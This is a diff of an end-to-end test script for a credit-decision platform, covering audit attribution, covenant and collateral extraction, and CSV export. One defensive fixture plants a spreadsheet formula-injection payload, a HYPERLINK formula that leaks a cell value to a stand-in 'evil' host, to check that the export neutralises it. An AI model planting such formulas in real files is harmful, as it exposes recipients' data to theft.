+                  {"templateKey": "FACILITY_AGREEMENT", "variables": {}}, actor="cad.officer")
+check("a second document generates in DRAFT",
+      st == 200 and (draft2 or {}).get("status") == "DRAFT", f"{st} {draft2}")
+doc2_id = (draft2 or {}).get("id")
+st, wd2 = call("POST", f"/decision/api/docs/{doc2_id}/withdraw", {}, actor="cad.officer")
+check("a DRAFT may be withdrawn by its own generator, with no reason (200)",
+      st == 200 and (wd2 or {}).get("status") == "WITHDRAWN"
+      and (wd2 or {}).get("withdrawnBy") == "cad.officer", f"{st} {wd2}")
+check("an ABSENT withdrawal reason is recorded as absent, not as an empty string",
+      wd2.get("withdrawReason") is None and wd2.get("confirmedBy") is None,
+      f"{wd2.get('withdrawReason')!r} / {wd2.get('confirmedBy')!r}")
+st, wd2_aud = call("GET", f"/decision/api/audit/subject?type=GeneratedDocument&id={doc2_id}")
+wd2_evts = [e for e in (wd2_aud or []) if e.get("eventType") == "DOCUMENT_WITHDRAWN"]
+check("a draft withdrawal is stamped as unwinding NO sign-off",
+      len(wd2_evts) == 1 and (wd2_evts[0].get("detail") or {}).get("unwoundSignOff") is False
+      and (wd2_evts[0].get("detail") or {}).get("withdrawnFrom") == "DRAFT",
+      str([e.get("detail") for e in wd2_evts]))
 
 print("== 39. AI narrative commentary (grounded · advisory · human-confirm) ==")
 sections = ["industry_outlook", "management_quality", "financial_commentary",
@@ -1264,8 +1832,26 @@ st, propc = call("POST", f"/decision/api/decisions/{ref}/credit-proposal/generat
 check("proposal regenerated after commentary confirm", st == 200 and "markdown" in (propc or {}), f"{st}")
 pmd = (propc or {}).get("markdown", "")
 snippet = fin["narrative"].strip()[:40]
-check("confirmed AI commentary is woven INTO the credit proposal (not a separate module)",
-      "AI commentary — human-confirmed" in pmd and snippet in pmd, snippet)
+check("confirmed advisory commentary is woven INTO the credit proposal (not a separate module)",
+      "Advisory commentary — human-confirmed" in pmd and snippet in pmd, snippet)
+# ATTRIBUTION of the woven block. It used to print "Advisory narrative drafted by AI and confirmed
+# by a named human" for every CONFIRMED row. On the shipped provider=none default CommentaryService
+# composes that prose with its deterministic draftXxx() builders and stamps COMMENTARY_DRAFTED
+# SYSTEM/engine, so the proposal — the document a client and an examiner actually read — was
+# asserting a model decision the trail already denies. Each block now follows the drafting run's own
+# observation, persisted on the row (ProposalCommentary.llmDrafted). These fail if the
+# unconditional claim comes back.
+check("the commentary row records the no-model observation of the run that drafted it",
+      conf.get("llmDrafted") is False, str(conf.get("llmDrafted")))
+check("the woven block states the narrative was composed deterministically, no model called",
+      "composed deterministically — no model was called" in pmd,
+      pmd[pmd.find("Advisory commentary"):][:320])
+check("the woven block labels the confirmed section with what actually drafted it, and its reviewer",
+      "deterministically composed, confirmed by credit.officer" in pmd,
+      pmd[pmd.find("Advisory commentary"):][:320])
+check("no AI-authorship claim survives anywhere in the proposal's commentary block",
+      "drafted by AI" not in pmd and "AI-drafted, confirmed by" not in pmd,
+      pmd[pmd.find("Advisory commentary"):][:320])
 # The authoritative rating is untouched by weaving in the advisory commentary.
 st, grade_after = call("GET", f"/risk/api/risk/{ref}")
 check("authoritative grade UNCHANGED after commentary woven into proposal",
@@ -1285,6 +1871,8 @@ check("achievable target → recommended scenario meets it",
       opt_hi["achievable"] and opt_hi["recommended"]["meetsTarget"]
       and opt_hi["recommended"]["raroc"] >= opt_hi["targetRaroc"] - 1e-6, str(opt_hi.get("recommended")))
 check("baseline scenario reflects current pricing", abs(opt_hi["baselineRate"] - opt_hi["scenarios"][0]["rate"]) < 1e-4, "")
+check("the optimiser publishes llmDrafted=false on provider=none (the goal-seek is arithmetic)",
+      opt_hi.get("llmDrafted") is False, f"llmDrafted={opt_hi.get('llmDrafted')!r}")
 # Unreachable target with tight caps
 st, opt_lo = call("POST", f"/risk/api/risk/{ref}/pricing/optimise",
                   {"targetRaroc": 5.0, "rateCap": 0.10, "feeBpsCap": 25, "maxCollateralCover": 0.2},
@@ -1401,8 +1989,20 @@ check("group suggestion exposes per-candidate reasoning signals",
       all(len(g.get("signals") or []) >= 1 for g in (sugg.get("groupMatches") or [])),
       f"signals={[g.get('signals') for g in (sugg.get('groupMatches') or [])]}")
 st, ca = call("GET", f"/counterparty/api/audit/subject?type=Counterparty&id={sib_a['reference']}")
-check("group identification stamped as an AI event",
-      st == 200 and any(e.get("eventType") == "GROUP_SUGGESTED" for e in (ca or [])), f"{st}")
+# CORRECTED (the label claimed "AI" while only asserting the event EXISTS). Group identification is
+# a deterministic fuzzy heuristic; a model only ever appends an advisory rationale sentence, and
+# with provider=none (what this suite runs under) none is called — so the honest stamp is
+# SYSTEM/engine, with capability=group-identification kept on the detail so the event still joins
+# back to the governed capability. Strengthened, not weakened: it now pins the attribution and the
+# capability name, so restoring an unconditional audit.ai on this no-model run fails here.
+check("group identification stamped as a governed advisory event (SYSTEM/engine, no model called)",
+      st == 200 and any(e.get("eventType") == "GROUP_SUGGESTED"
+                        and e.get("actorType") == "SYSTEM" and e.get("actor") == "engine"
+                        and (e.get("detail") or {}).get("capability") == "group-identification"
+                        and (e.get("detail") or {}).get("modelCall") is False
+                        for e in (ca or [])),
+      f"{st} " + str([(e.get("eventType"), e.get("actorType"), (e.get("detail") or {}).get("modelCall"))
+                      for e in (ca or []) if e.get("eventType") == "GROUP_SUGGESTED"]))
 
 # 43c. Human still tags — bring Meridian (cp_id, has live application) and the two siblings into grp
 call("POST", f"/counterparty/api/initiation/counterparties/{cp_id}/group/{grp['id']}", actor="rm.alice")
@@ -1478,13 +2078,28 @@ check("AUTHORITATIVE rating + pricing UNCHANGED by group insights / combined CP"
       f"{before_grade}/{before_rate} -> "
       f"{after_rs['rating']['finalGrade']}/{after_rs['pricing']['recommendedRate']}")
 
-# 43i. Audit — group-level AI events stamped
+# 43i. Audit — group-level governed-advisory events stamped.
+# Under the shipped default (config/llm.yml `provider: ${HELIX_LLM_PROVIDER:none}`) no model answers:
+# the group narrative comes from the deterministic composer and the combined proposal is pure
+# assembly over the already-produced insights. So both are SYSTEM/'engine' with modelCall false and
+# the governed capability on the detail — not actorType AI, which would assert a model decision that
+# never happened on this run.
 st, gaudit = call("GET", f"/decision/api/audit/subject?type=Group&id={grp['reference']}")
-check("group insights + combined proposal stamped as AI events",
+check("group insights + combined proposal stamped on the group's trail",
       st == 200
       and any(e.get("eventType") == "GROUP_INSIGHTS_GENERATED" for e in (gaudit or []))
       and any(e.get("eventType") == "GROUP_CREDIT_PROPOSAL_GENERATED" for e in (gaudit or [])),
       f"{st} types={[e.get('eventType') for e in (gaudit or [])]}")
+_gov_group = [e for e in (gaudit or [])
+              if e.get("eventType") in ("GROUP_INSIGHTS_GENERATED", "GROUP_CREDIT_PROPOSAL_GENERATED")]
+check("both are SYSTEM/'engine' with modelCall false and their capability named (no false AI stamp)",
+      len(_gov_group) >= 2
+      and all(e.get("actorType") == "SYSTEM" and e.get("actor") == "engine"
+              and (e.get("detail") or {}).get("modelCall") is False
+              and (e.get("detail") or {}).get("capability") in ("group-insights", "proposal-generator")
+              for e in _gov_group),
+      str([(e.get("eventType"), e.get("actorType"), e.get("actor"),
+            (e.get("detail") or {}).get("capability")) for e in _gov_group]))
 
 print("== 44. Covenant intelligence: extract-from-CP · certificate assessment (advisory) ==")
 # 44a. Extract covenant candidates from credit-proposal free text
@@ -1513,7 +2128,7 @@ check("INTEREST_COVERAGE candidate parsed (>=, 3.0)",
       str(by_metric.get("INTEREST_COVERAGE")))
 check("each candidate carries reasoning signals", all(len(e.get("signals") or []) >= 1 for e in ext))
 st, exaud = call("GET", f"/decision/api/audit/subject?type=Application&id={ref}")
-check("extraction stamped as AI event",
+check("extraction stamped as a governed-advisory event",
       any(e.get("eventType") == "COVENANT_EXTRACTED" for e in (exaud or [])), f"{st}")
 
 # 44b. Human gate: confirm NET_LEVERAGE with an edited (deliberately tight) threshold; reject INTEREST_COVERAGE
@@ -1564,7 +2179,7 @@ check("borrower 'Complied' DISAGREES with deterministic recompute (NET_LEVERAGE 
       and by_sys["NET_LEVERAGE"]["agreement"] is False,
       str(by_sys.get("NET_LEVERAGE")))
 st, assaud = call("GET", f"/decision/api/audit/subject?type=Application&id={ref}")
-check("certificate assessment stamped as AI event",
+check("certificate assessment stamped as a governed-advisory event",
       any(e.get("eventType") == "CERTIFICATE_ASSESSED" for e in (assaud or [])), "")
 # recomputeAvailable must surface on the entity so API consumers can tell
 # 'parser-only' from 'recomputed and agreed'.
@@ -1586,6 +2201,30 @@ st, freq_ext = call("POST", f"/decision/api/covenants/intel/{ref}/extract",
 dscr_freq = next((e for e in (freq_ext or []) if e.get("metric") == "DSCR"), None)
 check("'12-month projections' does NOT flip frequency to MONTHLY (word-boundary fix)",
       dscr_freq is not None and dscr_freq["testFrequency"] == "ANNUAL", str(dscr_freq))
+# 'detectOperator' must read a negation with words in between: "shall not be less than" is a FLOOR
+# (>=), "shall not be more than" a CEILING (<=). The adjacent-phrase list used to miss both, so the
+# floor fell through to "less than" and was proposed as the opposite covenant (<).
+neg_text = ("DSCR shall not be less than 1.25x, tested annually.\n"
+            "Net leverage shall not be more than 3.0x, tested annually.\n"
+            "The Borrower undertakes that the current ratio will be at least 1.10x, tested annually.")
+st, neg_ext = call("POST", f"/decision/api/covenants/intel/{ref}/extract", {"text": neg_text}, actor="analyst.user")
+neg = {e["metric"]: e for e in (neg_ext or [])}
+check("'shall not be less than 1.25x' is a FLOOR (>=), not '<'",
+      neg.get("DSCR", {}).get("operator") == ">=" and abs((neg.get("DSCR", {}).get("threshold") or 0) - 1.25) < 1e-6,
+      str(neg.get("DSCR")))
+check("'shall not be more than 3.0x' is a CEILING (<=), not '>'",
+      neg.get("NET_LEVERAGE", {}).get("operator") == "<=", str(neg.get("NET_LEVERAGE")))
+check("'undertakes ... at least' stays a FLOOR ('under' is word-bounded)",
+      neg.get("CURRENT_RATIO", {}).get("operator") == ">=", str(neg.get("CURRENT_RATIO")))
+# A method the route does not take is the caller's error (405 + Allow), never a 500.
+_req = urllib.request.Request(f"{GW}/origination/api/applications/{ref}/spread", method="GET")
+try:
+    urllib.request.urlopen(_req, timeout=15)
+    _st, _allow = 200, ""
+except urllib.error.HTTPError as _e:
+    _st, _allow = _e.code, _e.headers.get("Allow") or ""
+check("GET on the POST-only /spread route is 405 with an Allow header (was 500)",
+      _st == 405 and "POST" in _allow, f"{_st} Allow={_allow!r}")
 # 'detectStatus' must not match 'met' inside 'metrics'.
 status_text = "Key metrics: DSCR 2.00x — Complied."
 st, st_assess = call("POST", f"/decision/api/covenants/intel/{ref}/certificate/assess",
@@ -1663,8 +2302,48 @@ check("SEMI_ANNUAL MER renewal rolls forward by 6 months (2026-12-01), not +1 ye
       f"{st} status={sa_ver.get('status')} due={sa_ver.get('dueDate')}")
 
 print("== 45. Collateral intelligence: type-aware extraction · LTV revaluation · charge-Excel ==")
+# 45 (locked deal). The main deal is DECIDED, so its collateral of record is LOCKED (§16): the confirm that would
+# MATERIALISE a collateral onto it is refused 409 and leaves the extraction SUGGESTED. (It used to
+# create a real Collateral on the decided deal.) The collateral-intelligence lifecycle below therefore
+# runs on a STRUCTURING deal of the same obligor — spread, rated and confirmed, never routed — so its
+# authoritative-rating invariant still has a subject.
+st, locked_cols0 = call("GET", f"/origination/api/applications/{ref}/collaterals")
+st, locked_ex = call("POST", f"/origination/api/collateral-intel/{ref}/extract",
+                     {"documentKind": "VALUATION_REPORT",
+                      "text": "VALUATION REPORT\nProperty type: Warehouse\nMarket value: INR 4,80,00,000\n"
+                              "Valuation date: 2026-03-15\nValuer: Knight & Co Surveyors\n"}, actor="analyst.user")
+check("an extraction on the DECIDED deal is still produced (advisory, SUGGESTED)",
+      st == 200 and (locked_ex or {}).get("status") == "SUGGESTED", f"{st}")
+st, r = call("POST", f"/origination/api/collateral-intel/extractions/{(locked_ex or {}).get('id')}/confirm",
+             {"marketValue": 48000000, "perfectionStatus": "PERFECTED"}, actor="analyst.user")
+check("...but confirming it onto the DECIDED deal is refused (409) — no collateral of record is created",
+      st == 409, f"{st} {r}")
+st, locked_exs = call("GET", f"/origination/api/collateral-intel/{ref}/extractions")
+_still = next((x for x in (locked_exs or []) if x.get("id") == (locked_ex or {}).get("id")), {})
+st2, locked_cols1 = call("GET", f"/origination/api/applications/{ref}/collaterals")
+check("INVARIANT: the refused confirm left the extraction SUGGESTED and the decided deal's collaterals unchanged",
+      _still.get("status") == "SUGGESTED" and _still.get("linkedCollateralId") is None
+      and json.dumps(locked_cols1, sort_keys=True) == json.dumps(locked_cols0, sort_keys=True),
+      f"{_still.get('status')} {len(locked_cols0 or [])} -> {len(locked_cols1 or [])}")
+
+st, _col_app = call("POST", "/origination/api/applications", {
+    "counterpartyId": cp_id, "counterpartyRef": cp["reference"], "counterpartyName": cp["legalName"],
+    "jurisdiction": "IN-RBI", "segment": "MID_CORPORATE", "facilityType": "TERM_LOAN",
+    "requestedAmount": 100_000_000, "currency": "INR", "tenorMonths": 36, "purpose": "Collateral intelligence",
+    "collateralType": "PROPERTY", "collateralValue": 150_000_000, "secured": True}, actor="rm.user")
+check("structuring deal for the collateral-intelligence lifecycle created", st == 200, f"{st} {_col_app}")
+col_ref = _col_app["reference"]
+call("POST", f"/origination/api/applications/{col_ref}/spread", {"periods": [
+    period("FY2024", "IND_AS", 5e9, 3.2e9, 0.9e9, 0.2e9, 0.15e9, 0.12e9, 6e9, 2.5e9, 0.6e9, 1.5e9, 0.5e9, 1.2e9, 0.2e9, 2.8e9, 0.7e9),
+    period("FY2023", "IND_AS", 4.5e9, 2.95e9, 0.85e9, 0.18e9, 0.16e9, 0.10e9, 5.6e9, 2.3e9, 0.5e9, 1.45e9, 0.55e9, 1.25e9, 0.2e9, 2.5e9, 0.6e9)]},
+    actor="analyst.user")
+call("POST", f"/origination/api/applications/{col_ref}/spread/confirm", actor="credit.officer")
+call("POST", f"/risk/api/risk/{col_ref}/rate", actor="analyst.user")
+st, _col_rating = call("POST", f"/risk/api/risk/{col_ref}/rating/confirm", actor="credit.officer")
+check("...spread, rated and its rating confirmed (never routed: the structure stays open)",
+      st == 200 and (_col_rating or {}).get("confirmed") is True, f"{st}")
 # 45a. Snapshot the authoritative rating for the unchanged-by-collateral invariant
-st, pre_col = call("GET", f"/risk/api/risk/{ref}")
+st, pre_col = call("GET", f"/risk/api/risk/{col_ref}")
 pre_col_grade = pre_col["rating"]["finalGrade"]
 
 # 45b. Extract from a property valuation report
@@ -1678,7 +2357,7 @@ val_text = (
     "Valuer: Knight & Co Surveyors\n"
     "Area: 28000 sqft\n"
 )
-st, col_ex = call("POST", f"/origination/api/collateral-intel/{ref}/extract",
+st, col_ex = call("POST", f"/origination/api/collateral-intel/{col_ref}/extract",
                   {"documentKind": "VALUATION_REPORT", "text": val_text}, actor="analyst.user")
 check("valuation extraction returns SUGGESTED candidate",
       st == 200 and col_ex["status"] == "SUGGESTED" and col_ex["advisory"] is True, f"{st}")
@@ -1721,14 +2400,14 @@ ins_text = (
     "Premium: AED 175,000\n"
     "Valid until: 2027-03-14\n"
 )
-st, ins_ex = call("POST", f"/origination/api/collateral-intel/{ref}/extract",
+st, ins_ex = call("POST", f"/origination/api/collateral-intel/{col_ref}/extract",
                   {"documentKind": "INSURANCE_POLICY", "text": ins_text}, actor="analyst.user")
 check("insurance extraction parsed policy + insurer + sumInsured + validUntil",
       st == 200 and all(k in ins_ex["fields"] for k in ("policyNo", "insurerName", "sumInsured", "validUntil"))
       and not ins_ex["missingMandatory"],
       f"missing={ins_ex.get('missingMandatory')} fields={list(ins_ex['fields'].keys())}")
 
-st, veh_ex = call("POST", f"/origination/api/collateral-intel/{ref}/extract",
+st, veh_ex = call("POST", f"/origination/api/collateral-intel/{col_ref}/extract",
                   {"documentKind": "VEHICLE_RC", "text": "Vehicle: Tata 5252.S\nMake: Tata\nModel: 5252.S"},
                   actor="analyst.user")
 check("vehicle extraction surfaces missing mandatory fields",
@@ -1738,7 +2417,7 @@ st, veh_rej = call("POST", f"/origination/api/collateral-intel/extractions/{veh_
 check("reject path -> REJECTED", st == 200 and veh_rej["status"] == "REJECTED", f"{st}")
 
 # 45e. Snapshot live collateral MV before revaluation (for the apply-step assertion)
-st, cols_before = call("GET", f"/origination/api/applications/{ref}/collaterals")
+st, cols_before = call("GET", f"/origination/api/applications/{col_ref}/collaterals")
 target = next((c for c in cols_before if c["id"] == collateral_id), None)
 check("live collateral on file pre-revaluation",
       target is not None and abs(target["marketValue"] - 48000000) < 1, str(target))
@@ -1753,12 +2432,12 @@ check("revaluation produced LTV breach (drawn 24m / new 20m = 1.20 > 0.80)",
       and abs(reval["ltvAfter"] - 1.20) < 1e-6 and reval["confirmStatus"] == "PENDING", f"{st} {reval}")
 check("revaluation stamped as AI advisory event (audit + flag)",
       reval["triggeredBy"] == "risk.officer", f"triggeredBy={reval.get('triggeredBy')}")
-st, reval_aud = call("GET", f"/origination/api/audit/subject?type=Application&id={ref}")
+st, reval_aud = call("GET", f"/origination/api/audit/subject?type=Application&id={col_ref}")
 check("COLLATERAL_REVALUED stamped on the application audit trail",
       any(e.get("eventType") == "COLLATERAL_REVALUED" for e in (reval_aud or [])), "")
 
 # 45g. INVARIANT — pending revaluation does NOT mutate live collateral MV
-st, cols_mid = call("GET", f"/origination/api/applications/{ref}/collaterals")
+st, cols_mid = call("GET", f"/origination/api/applications/{col_ref}/collaterals")
 mid_target = next((c for c in cols_mid if c["id"] == collateral_id), None)
 check("live collateral MV UNCHANGED by pending revaluation",
       mid_target is not None and abs(mid_target["marketValue"] - 48000000) < 1,
@@ -1772,7 +2451,7 @@ check("revaluation APPLIED on human confirm",
 st, re_apply = call("POST", f"/origination/api/collateral-intel/revaluations/{reval['id']}/review",
                     {"apply": True}, actor="analyst.user")
 check("re-review rejected (already APPLIED, 409)", st == 409, f"{st}")
-st, cols_after = call("GET", f"/origination/api/applications/{ref}/collaterals")
+st, cols_after = call("GET", f"/origination/api/applications/{col_ref}/collaterals")
 after_target = next((c for c in cols_after if c["id"] == collateral_id), None)
 check("live collateral MV updated only AFTER human apply",
       after_target is not None and abs(after_target["marketValue"] - 20000000) < 1,
@@ -1784,13 +2463,13 @@ st, reval2 = call("POST", f"/origination/api/collateral-intel/collaterals/{colla
                    "trigger": "PERIODIC", "ltvThreshold": 0.80}, actor="risk.officer")
 check("benign revaluation flagged INFO (LTV 0.40 < 0.80)",
       st == 200 and reval2["ltvBreached"] is False and reval2["alertSeverity"] == "INFO", f"{st} {reval2}")
-st, revals = call("GET", f"/origination/api/collateral-intel/{ref}/revaluations")
+st, revals = call("GET", f"/origination/api/collateral-intel/{col_ref}/revaluations")
 check("revaluations listed in descending order", st == 200 and len(revals) >= 2 and revals[0]["id"] > revals[1]["id"], f"{st}")
 
 # 45j. Charge-Excel — CSV (Excel-compatible)
 import urllib.request
 gw = "http://localhost:8080"
-req_csv = urllib.request.Request(f"{gw}/origination/api/collateral-intel/{ref}/charge-excel",
+req_csv = urllib.request.Request(f"{gw}/origination/api/collateral-intel/{col_ref}/charge-excel",
                                  headers={"X-Actor": "credit.ops"})
 with urllib.request.urlopen(req_csv, timeout=30) as r:
     csv_status = r.status
@@ -1808,13 +2487,13 @@ check("charge-Excel header + per-collateral rows",
 
 # 45j.1 CSV / formula-injection defang — register collateral whose description starts
 # with a formula trigger and verify the export prefixes it with a single apostrophe.
-st, evil_col = call("POST", f"/origination/api/applications/{ref}/collaterals",
+st, evil_col = call("POST", f"/origination/api/applications/{col_ref}/collaterals",
                     {"collateralType": "PROPERTY",
                      "description": "=HYPERLINK(\"http://evil/?leak=A1\",\"click\")",
                      "marketValue": 1000000.0, "haircut": 0.5,
                      "perfectionStatus": "IN_PROGRESS"}, actor="analyst.user")
 check("collateral with formula-trigger description created (test fixture)", st == 200, f"{st}")
-req_csv2 = urllib.request.Request(f"{gw}/origination/api/collateral-intel/{ref}/charge-excel",
+req_csv2 = urllib.request.Request(f"{gw}/origination/api/collateral-intel/{col_ref}/charge-excel",
                                   headers={"X-Actor": "credit.ops"})
 with urllib.request.urlopen(req_csv2, timeout=30) as r:
     csv2_body = r.read().decode()
@@ -1837,7 +2516,7 @@ st, bad_date = call("POST", f"/origination/api/collateral-intel/collaterals/{col
 check("invalid effectiveDate rejected (400, not 500)", st == 400, f"{st}")
 
 # 45k. INVARIANT — authoritative rating untouched by collateral intelligence
-st, post_col = call("GET", f"/risk/api/risk/{ref}")
+st, post_col = call("GET", f"/risk/api/risk/{col_ref}")
 check("AUTHORITATIVE rating UNCHANGED by collateral extraction + revaluation",
       post_col["rating"]["finalGrade"] == pre_col_grade,
       f"{pre_col_grade} -> {post_col['rating']['finalGrade']}")
@@ -1856,6 +2535,17 @@ check("CPT generated (v1, DRAFT, advisory)",
       and cpt1["advisory"] is True and cpt1["counterpartyReference"] == cp["reference"], f"{st}")
 check("CPT pulls live application count (Meridian has ≥1 application)",
       cpt1["applicationCount"] >= 1, f"appCount={cpt1.get('applicationCount')}")
+# The PERSISTED provenance column, rendered verbatim by Cpt.tsx under "Full CPT". It was the literal
+# "ai:cpt-generator" on EVERY run, while the same method's rendered provenance bullet had already
+# been corrected to branch on whether a model drafted the narrative — so the column and the artefact
+# contradicted each other and the screen showed the false one. Asserted as an EQUALITY, and together
+# with the artefact so the two cannot drift apart again. e2e_llm asserts the "ai:" arm.
+check("CPT generatedBy follows the run: engine:cpt-generator on provider=none, NOT 'ai:'",
+      cpt1.get("generatedBy") == "engine:cpt-generator", f"generatedBy={cpt1.get('generatedBy')!r}")
+check("...and the CPT artefact's own provenance bullet AGREES with that column",
+      "no model was called" in (cpt1.get("markdown") or "")
+      and "AI-assisted narrative" not in (cpt1.get("markdown") or ""),
+      "the rendered provenance section disagrees with generatedBy")
 # CPT must resolve the real group reference for tagged counterparties — not the synthetic
 # "GROUP_ID:<numeric>" placeholder that was emitted before the groupByIdOrNull lookup landed.
 # Meridian was tagged to `grp` in §43, so the CPT here should carry grp.reference.
@@ -1934,7 +2624,7 @@ check("CPT cites the upstream services (grounding)",
           ("counterparty", "applications", "riskPerApp", "audit")),
       str(cpt1.get("citations")))
 st, cpt_aud = call("GET", f"/decision/api/audit/subject?type=Counterparty&id={cp['reference']}")
-check("CPT generation stamped as AI event (decision-service audit)",
+check("CPT generation stamped as a governed-advisory event (decision-service audit)",
       st == 200 and any(e.get("eventType") == "CPT_GENERATED" for e in (cpt_aud or [])),
       f"{st} types={[e.get('eventType') for e in (cpt_aud or [])]}")
 
